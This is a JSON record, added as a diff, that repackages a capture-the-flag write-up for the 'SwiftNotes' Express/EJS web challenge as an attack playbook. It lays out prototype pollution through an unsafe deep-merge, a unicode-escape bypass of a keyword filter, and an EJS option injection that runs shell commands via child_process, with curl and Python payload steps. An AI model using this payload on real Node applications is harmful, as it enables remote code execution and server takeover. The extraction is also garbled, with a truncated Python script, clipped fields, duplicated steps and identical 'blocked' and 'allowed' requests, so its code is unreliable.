@@ -1,0 +1,273 @@
+{
+  "id": "legeek117-battlectf2026-writeups-6c7cb1ba150a",
+  "technique_id": "TECH-B9F48E001C8B4561",
+  "name": "SwiftNotes — Writeup",
+  "category": "web",
+  "schema_category": "web_exploitation",
+  "subcategory": "prototype_pollution",
+  "platform": "Unknown",
+  "difficulty": "",
+  "os": "",
+  "services": [
+    "http"
+  ],
+  "technologies": [
+    "Node.js",
+    "Express",
+    "Python"
+  ],
+  "description": "SwiftNotes is a small Express/EJS \"team note-taking\" app. Users register, write notes, and have a settings object (theme, notifications). The description hints that the preferences-sync endpoint folds partial client JSON into the server-side settings object — a classic setup for prototype pollution.",
+  "concept": "merge(user.settings, req.body) lets an authenticated user send {\"proto\": {...}} as the JSON body. Because the merge function recurses into target[key] for object values without checking hasOwnProperty/blacklisting dangerous keys, sending proto. mutates Object.prototype directly — a global, process-wide prototype pollution, affecting every object in the Node process from then on (not just the current user's settings). This alone is only a DoS/data-integrity primitive — the real payoff is that EJS (the view engine used by res.render) reads several of its compile options via plain property access on an options object that is not its own (opts.outputFunctionName, opts.localsName, opts.client, op",
+  "objective": "Reproduce the documented solution for SwiftNotes — Writeup and recover the flag.",
+  "prerequisites": [
+    "express ^4.18.2, ejs ^3.1.0, express-session ^1.17.3."
+  ],
+  "indicators": [
+    "2. Recon",
+    "2. Recon (command 2)",
+    "4. Exploit",
+    "4. Exploit (command 2)"
+  ],
+  "flag_method": {
+    "method": "Not explicitly documented in the source.",
+    "format": "<REDACTED_FLAG>"
+  },
+  "lessons_learned": [
+    "Never deep-merge untrusted JSON into a long-lived object without",
+    "Prototype pollution in Node is process-wide and promotes trivially",
+    "WAF literal-string filtering is not a substitute for input"
+  ],
+  "negative_results": [],
+  "source": {
+    "repository": "Legeek117/battlectf2026_writeups",
+    "url": "https://github.com/Legeek117/battlectf2026_writeups/blob/22ceb19d52c85bcfcd4bdc0c2395ebe352178bad/writeups/web/swiftnotes.md",
+    "author": "Legeek117",
+    "license": "not stated",
+    "path": "writeups/web/swiftnotes.md",
+    "commit": "22ceb19d52c85bcfcd4bdc0c2395ebe352178bad",
+    "retrieved_at": "2026-11-26T18:01:08.909756+00:00",
+    "content_sha256": "342907f941fc3943266888510dc88d63b3989b8565c14b7ea399f4633fcbad04",
+    "usage_note": "Derived methodology from a public write-up; original prose remains under the source repository's terms.",
+    "playbook_sha256": "fd47fe190dbc26752d335e7c4dcd6c17cbc7c65c3f31c311e9c85f90f367635b",
+    "static_validation": {
+      "method": "static_parse_only",
+      "note": "Snippets were parsed by a local interpreter but not executed.",
+      "checked": 4,
+      "passed": 3,
+      "failed": 1,
+      "skipped": 1,
+      "failures": [
+        {
+          "step": 4,
+          "kind": "bash",
+          "error": "bash: line 2: `fn = ('function(s){try{return process.mainModule.require(\"child_process\")''"
+        }
+      ]
+    },
+    "extractor_version": "3",
+    "format": "markdown",
+    "source_urls": [
+      "https://github.com/Legeek117/battlectf2026_writeups/blob/22ceb19d52c85bcfcd4bdc0c2395ebe352178bad/writeups/web/swiftnotes.md"
+    ]
+  },
+  "source_urls": [
+    "https://github.com/Legeek117/battlectf2026_writeups/blob/22ceb19d52c85bcfcd4bdc0c2395ebe352178bad/writeups/web/swiftnotes.md"
+  ],
+  "source_repository": "Legeek117/battlectf2026_writeups",
+  "author": "Legeek117",
+  "license": "not stated",
+  "verification": {
+    "status": "imported",
+    "tested": false,
+    "notes": "Extracted from a public write-up; not independently executed. Static parse check: 3/4 snippets parsed; none executed.",
+    "evidence": "",
+    "updated_at": "2026-11-26T18:01:08.909825+00:00"
+  },
+  "validation_status": "unverified",
+  "validation_notes": "Extracted from a public write-up; not independently reproduced or executed in a challenge environment.",
+  "when": {
+    "signals": [
+      "SwiftNotes — Writeup",
+      "prototype_pollution",
+      "Unknown"
+    ],
+    "services": [
+      "http"
+    ],
+    "os": ""
+  },
+  "steps": [
+    {
+      "id": "2-recon",
+      "phase": "recon",
+      "title": "2. Recon",
+      "action": "Given source (server.js + package.json): utils/merge.js was not shipped with the public source, but its behavior is inferable (and confirmed live): it is a naive recursive deep-merge that walks the source object with something like for...in and does target[key] = merge(target[key] || {}, source[key]) for nested objects, without blacklisting proto / constructor / prototype. Dependencies: express ^4.18.2, ejs ^3.1.0, express-session ^1.17.3. No admin route, no role system is present anywhere in se",
+      "purpose": "",
+      "precondition": "express ^4.18.2, ejs ^3.1.0, express-session ^1.17.3.",
+      "command": "",
+      "code": "const merge = require('./utils/merge');\n...\napp.post('/api/settings', requireAuth, (req, res) => {\n  const user = users[req.session.username];\n  merge(user.settings, req.body || {});\n  res.json({ ok: true, settings: user.settings });\n});",
+      "language": "js",
+      "tool": "",
+      "expected": "returns 403 {\"error\":\"request blocked by security policy\"} whenever the raw request body contains certain literal substrings, notably proto and outputFunctionName.",
+      "next_step": "4. Exploit",
+      "fallback": "",
+      "risk": "low"
+    },
+    {
+      "id": "2-recon-command-2",
+      "phase": "recon",
+      "title": "2. Recon (command 2)",
+      "action": "Given source (server.js + package.json): utils/merge.js was not shipped with the public source, but its behavior is inferable (and confirmed live): it is a naive recursive deep-merge that walks the source object with something like for...in and does target[key] = merge(target[key] || {}, source[key]) for nested objects, without blacklisting proto / constructor / prototype. Dependencies: express ^4.18.2, ejs ^3.1.0, express-session ^1.17.3. No admin route, no role system is present anywhere in se",
+      "purpose": "",
+      "precondition": "",
+      "command": "curl ... -d '{\"__proto__\":{\"pollutedTest\":\"yes\"}}'      -> 403 blocked\ncurl ... -d '{\"__proto__\":{\"pollutedTest\":\"yes\"}}'  -> 200 OK",
+      "code": "",
+      "language": "bash",
+      "tool": "",
+      "expected": "returns 403 {\"error\":\"request blocked by security policy\"} whenever the raw request body contains certain literal substrings, notably proto and outputFunctionName.",
+      "next_step": "4. Exploit",
+      "fallback": "",
+      "risk": "low"
+    },
+    {
+      "id": "4-exploit",
+      "phase": "exploitation",
+      "title": "4. Exploit",
+      "action": "Register/login as a normal user (no special privileges needed — the pollution is global, any authenticated account reaches it): Pollute Object.prototype.client = true and Object.prototype.escapeFunction = \"\", bypassing the WAF's literal-string filter with \\u escapes in the JSON keys: Note: require is not in scope inside a function created by the Function constructor (it's module-scoped in Node, not global), so the payload reaches Node's child_process module via the global process object instead:",
+      "purpose": "",
+      "precondition": "",
+      "command": "curl -s -c cookies.txt -X POST http://{target_ip}:3000/register \\\n     -d \"username=tester1&password=<REDACTED_SECRET>\"",
+      "code": "",
+      "language": "bash",
+      "tool": "",
+      "expected": "Logout (total 76\ndrwxr-xr-x   1 root root 4096 Oct 15 01:43 .\n...\n-r--r--r-- 1 root root   38 Oct 15 01:43 flag.txt   # (from `ls -la /data /app`)\n)",
+      "next_step": "",
+      "fallback": "",
+      "risk": "low"
+    },
+    {
+      "id": "4-exploit-command-2",
+      "phase": "exploitation",
+      "title": "4. Exploit (command 2)",
+      "action": "Register/login as a normal user (no special privileges needed — the pollution is global, any authenticated account reaches it): Pollute Object.prototype.client = true and Object.prototype.escapeFunction = \"\", bypassing the WAF's literal-string filter with \\u escapes in the JSON keys: Note: require is not in scope inside a function created by the Function constructor (it's module-scoped in Node, not global), so the payload reaches Node's child_process module via the global process object instead:",
+      "purpose": "",
+      "precondition": "",
+      "command": "python3 - &1'\nfn = ('function(s){try{return process.mainModule.require(\"child_process\")'\n      '.execSync(' + json.dumps(cmd) + ',{maxBuffer:1024*1024}).toString()}'\n      'catch(e){return String(e)}}')\nbody = '{\"' + proto + '\":{\"client\":true,\"escapeFunction\":' + json.dumps(fn) + '}}'\nopen('rce.json','w').write(body)\nEOF\n\ncurl -s -b cookies.txt -X POST http://{target_ip}:3000/api/settings \\\n     -H 'Content-Type: application/json' --data @rce.json",
+      "code": "",
+      "language": "bash",
+      "tool": "",
+      "expected": "Logout (total 76\ndrwxr-xr-x   1 root root 4096 Oct 15 01:43 .\n...\n-r--r--r-- 1 root root   38 Oct 15 01:43 flag.txt   # (from `ls -la /data /app`)\n)",
+      "next_step": "",
+      "fallback": "",
+      "risk": "low"
+    },
+    {
+      "id": "4-exploit-command-3",
+      "phase": "exploitation",
+      "title": "4. Exploit (command 3)",
+      "action": "Register/login as a normal user (no special privileges needed — the pollution is global, any authenticated account reaches it): Pollute Object.prototype.client = true and Object.prototype.escapeFunction = \"\", bypassing the WAF's literal-string filter with \\u escapes in the JSON keys: Note: require is not in scope inside a function created by the Function constructor (it's module-scoped in Node, not global), so the payload reaches Node's child_process module via the global process object instead:",
+      "purpose": "",
+      "precondition": "",
+      "command": "curl -s -b cookies.txt http://{target_ip}:3000/notes",
+      "code": "",
+      "language": "bash",
+      "tool": "",
+      "expected": "Logout (total 76\ndrwxr-xr-x   1 root root 4096 Oct 15 01:43 .\n...\n-r--r--r-- 1 root root   38 Oct 15 01:43 flag.txt   # (from `ls -la /data /app`)\n)",
+      "next_step": "",
+      "fallback": "",
+      "risk": "low"
+    }
+  ],
+  "phases": [
+    {
+      "id": "2-recon",
+      "phase": "recon",
+      "title": "2. Recon",
+      "action": "Given source (server.js + package.json): utils/merge.js was not shipped with the public source, but its behavior is inferable (and confirmed live): it is a naive recursive deep-merge that walks the source object with something like for...in and does target[key] = merge(target[key] || {}, source[key]) for nested objects, without blacklisting proto / constructor / prototype. Dependencies: express ^4.18.2, ejs ^3.1.0, express-session ^1.17.3. No admin route, no role system is present anywhere in se",
+      "purpose": "",
+      "precondition": "express ^4.18.2, ejs ^3.1.0, express-session ^1.17.3.",
+      "command": "",
+      "code": "const merge = require('./utils/merge');\n...\napp.post('/api/settings', requireAuth, (req, res) => {\n  const user = users[req.session.username];\n  merge(user.settings, req.body || {});\n  res.json({ ok: true, settings: user.settings });\n});",
+      "language": "js",
+      "tool": "",
+      "expected": "returns 403 {\"error\":\"request blocked by security policy\"} whenever the raw request body contains certain literal substrings, notably proto and outputFunctionName.",
+      "next_step": "4. Exploit",
+      "fallback": "",
+      "risk": "low"
+    },
+    {
+      "id": "2-recon-command-2",
+      "phase": "recon",
+      "title": "2. Recon (command 2)",
+      "action": "Given source (server.js + package.json): utils/merge.js was not shipped with the public source, but its behavior is inferable (and confirmed live): it is a naive recursive deep-merge that walks the source object with something like for...in and does target[key] = merge(target[key] || {}, source[key]) for nested objects, without blacklisting proto / constructor / prototype. Dependencies: express ^4.18.2, ejs ^3.1.0, express-session ^1.17.3. No admin route, no role system is present anywhere in se",
+      "purpose": "",
+      "precondition": "",
+      "command": "curl ... -d '{\"__proto__\":{\"pollutedTest\":\"yes\"}}'      -> 403 blocked\ncurl ... -d '{\"__proto__\":{\"pollutedTest\":\"yes\"}}'  -> 200 OK",
+      "code": "",
+      "language": "bash",
+      "tool": "",
+      "expected": "returns 403 {\"error\":\"request blocked by security policy\"} whenever the raw request body contains certain literal substrings, notably proto and outputFunctionName.",
+      "next_step": "4. Exploit",
+      "fallback": "",
+      "risk": "low"
+    },
+    {
+      "id": "4-exploit",
+      "phase": "exploitation",
+      "title": "4. Exploit",
+      "action": "Register/login as a normal user (no special privileges needed — the pollution is global, any authenticated account reaches it): Pollute Object.prototype.client = true and Object.prototype.escapeFunction = \"\", bypassing the WAF's literal-string filter with \\u escapes in the JSON keys: Note: require is not in scope inside a function created by the Function constructor (it's module-scoped in Node, not global), so the payload reaches Node's child_process module via the global process object instead:",
+      "purpose": "",
+      "precondition": "",
+      "command": "curl -s -c cookies.txt -X POST http://{target_ip}:3000/register \\\n     -d \"username=tester1&password=<REDACTED_SECRET>\"",
+      "code": "",
+      "language": "bash",
+      "tool": "",
+      "expected": "Logout (total 76\ndrwxr-xr-x   1 root root 4096 Oct 15 01:43 .\n...\n-r--r--r-- 1 root root   38 Oct 15 01:43 flag.txt   # (from `ls -la /data /app`)\n)",
+      "next_step": "",
+      "fallback": "",
+      "risk": "low"
+    },
+    {
+      "id": "4-exploit-command-2",
+      "phase": "exploitation",
+      "title": "4. Exploit (command 2)",
+      "action": "Register/login as a normal user (no special privileges needed — the pollution is global, any authenticated account reaches it): Pollute Object.prototype.client = true and Object.prototype.escapeFunction = \"\", bypassing the WAF's literal-string filter with \\u escapes in the JSON keys: Note: require is not in scope inside a function created by the Function constructor (it's module-scoped in Node, not global), so the payload reaches Node's child_process module via the global process object instead:",
+      "purpose": "",
+      "precondition": "",
+      "command": "python3 - &1'\nfn = ('function(s){try{return process.mainModule.require(\"child_process\")'\n      '.execSync(' + json.dumps(cmd) + ',{maxBuffer:1024*1024}).toString()}'\n      'catch(e){return String(e)}}')\nbody = '{\"' + proto + '\":{\"client\":true,\"escapeFunction\":' + json.dumps(fn) + '}}'\nopen('rce.json','w').write(body)\nEOF\n\ncurl -s -b cookies.txt -X POST http://{target_ip}:3000/api/settings \\\n     -H 'Content-Type: application/json' --data @rce.json",
+      "code": "",
+      "language": "bash",
+      "tool": "",
+      "expected": "Logout (total 76\ndrwxr-xr-x   1 root root 4096 Oct 15 01:43 .\n...\n-r--r--r-- 1 root root   38 Oct 15 01:43 flag.txt   # (from `ls -la /data /app`)\n)",
+      "next_step": "",
+      "fallback": "",
+      "risk": "low"
+    },
+    {
+      "id": "4-exploit-command-3",
+      "phase": "exploitation",
+      "title": "4. Exploit (command 3)",
+      "action": "Register/login as a normal user (no special privileges needed — the pollution is global, any authenticated account reaches it): Pollute Object.prototype.client = true and Object.prototype.escapeFunction = \"\", bypassing the WAF's literal-string filter with \\u escapes in the JSON keys: Note: require is not in scope inside a function created by the Function constructor (it's module-scoped in Node, not global), so the payload reaches Node's child_process module via the global process object instead:",
+      "purpose": "",
+      "precondition": "",
+      "command": "curl -s -b cookies.txt http://{target_ip}:3000/notes",
+      "code": "",
+      "language": "bash",
+      "tool": "",
+      "expected": "Logout (total 76\ndrwxr-xr-x   1 root root 4096 Oct 15 01:43 .\n...\n-r--r--r-- 1 root root   38 Oct 15 01:43 flag.txt   # (from `ls -la /data /app`)\n)",
+      "next_step": "",
+      "fallback": "",
+      "risk": "low"
+    }
+  ],
+  "tools": [
+    "curl",
+    "python"
+  ],
+  "playbook_type": "challenge",
+  "success_count": 0,
+  "failure_count": 0,
+  "pending_review": [],
+  "created_at": "2026-11-26T18:01:09.642046+00:00",
+  "updated_at": "2026-11-26T18:01:09.642061+00:00"
+}
